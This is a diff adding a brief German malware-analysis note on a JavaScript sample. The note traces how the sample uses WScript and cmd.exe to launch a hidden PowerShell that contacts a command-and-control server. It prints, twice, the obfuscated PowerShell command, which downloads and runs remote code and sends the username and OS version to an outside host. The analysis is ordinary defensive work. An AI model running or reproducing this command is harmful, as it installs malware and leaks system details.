@@ -1,0 +1,8 @@
+1. dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js
+1. Wscirpt start eine cmd.exe
+"C:\Windows\System32\cmd.exe /c start /b notepad C:\Users\besto\Desktop\Malware\dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js & powershell -w hidden IE`x(Ne`w-Obj`ect Net.WebC`lient).DownLoadString('http://t.z'+'z3r0.com/7p.php?0.7*mail_js*besto*MRHOST*'+[Environment]::OSVersion.version.Major);bpu ('http://t.z'+'z3r0.com/mail.jsp?js_0.7')"
+	dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js wird mit WScript.exe gestartet
+2. cmd.exe öffnet das Notpad.exe mit dem ihnalt von dem js file
+	"notepad  C:\Users\besto\Desktop\Malware\dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js "
+3. cmd.exe startet ein verstecktes powershell, welches dann die verbindung C&C Server herstellt.
+	powershell  -w hidden IE`x(Ne`w-Obj`ect Net.WebC`lient).DownLoadString('http://t.z'+'z3r0.com/7p.php?0.7*mail_js*besto*MRHOST*'+[Environment]::OSVersion.version.Major);bpu ('http://t.z'+'z3r0.com/mail.jsp?js_0.7')"	[Child PID: 2136]
